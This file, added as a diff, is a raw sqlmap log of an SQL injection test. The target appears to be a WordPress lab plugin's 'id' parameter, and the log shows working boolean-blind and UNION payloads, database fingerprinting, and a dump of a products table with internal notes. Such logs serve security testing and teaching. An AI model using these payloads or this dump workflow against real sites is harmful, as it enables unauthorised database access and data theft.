@@ -1,0 +1,65 @@
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.10.11#stable}
+|_ -| . [)]     | .'| . |
+|___|_  [']_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 23:23:21 /2026-12-05/
+
+[23:23:21] [INFO] testing connection to the target URL
+[23:23:21] [INFO] checking if the target is protected by some kind of WAF/IPS
+[23:23:21] [INFO] testing if the target URL content is stable
+[23:23:22] [INFO] target URL content is stable
+[23:23:22] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be SQL injectable
+[23:23:22] [INFO] testing for SQL injection on GET parameter 'id'
+[23:23:22] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[23:23:22] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable 
+[23:23:22] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[23:23:22] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[23:23:22] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[23:23:22] [INFO] target URL appears to have 3 columns in query
+[23:23:22] [WARNING] reflective value(s) found and filtering out
+[23:23:22] [INFO] GET parameter 'id' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 17 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: action=lab_item&id=1 AND 2749=2749
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: action=lab_item&id=1 UNION ALL SELECT NULL,NULL,CONVERT(CONCAT(0x716a707671,0x4f53654b4d70416b4375437673716866795773436c4951755050414e47675a62624d6d4376444d4c,0x7176767071) USING utf8mb4) COLLATE utf8mb4_bin-- -
+---
+[23:23:22] [INFO] testing MySQL
+[23:23:22] [INFO] confirming MySQL
+[23:23:22] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Debian
+web application technology: PHP 8.3.37, Apache 2.4.71
+back-end DBMS: MySQL >= 5.0.0 (MariaDB fork)
+[23:23:22] [INFO] fetching current user
+current user: 'wp@%'
+[23:23:22] [INFO] fetching current database
+current database: 'wp'
+[23:23:22] [INFO] fetching columns for table 'wp_lab_items' in database 'wp'
+[23:23:22] [INFO] fetching entries for table 'wp_lab_items' in database 'wp'
+Database: wp
+Table: wp_lab_items
+[3 entries]
++----+-------+-----------------+------------------------------------------------------+
+| id | price | name            | internal_note                                        |
++----+-------+-----------------+------------------------------------------------------+
+| 1  | 12.50 | Canvas tote bag | supplier cost 5.10, contact: purchasing@example.test |
+| 2  | 8.00  | Enamel mug      | supplier cost 3.20, reorder at 40 units              |
+| 3  | 6.25  | Notebook, A5    | supplier cost 2.05, do not discount below 5.00       |
++----+-------+-----------------+------------------------------------------------------+
+
+[23:23:22] [INFO] table 'wp.wp_lab_items' dumped to CSV file '/root/.local/share/sqlmap/output/wordpress/dump/wp/wp_lab_items.csv'
+[23:23:22] [INFO] fetched data logged to text files under '/root/.local/share/sqlmap/output/wordpress'
+
+[*] ending @ 23:23:22 /2026-12-05/
+
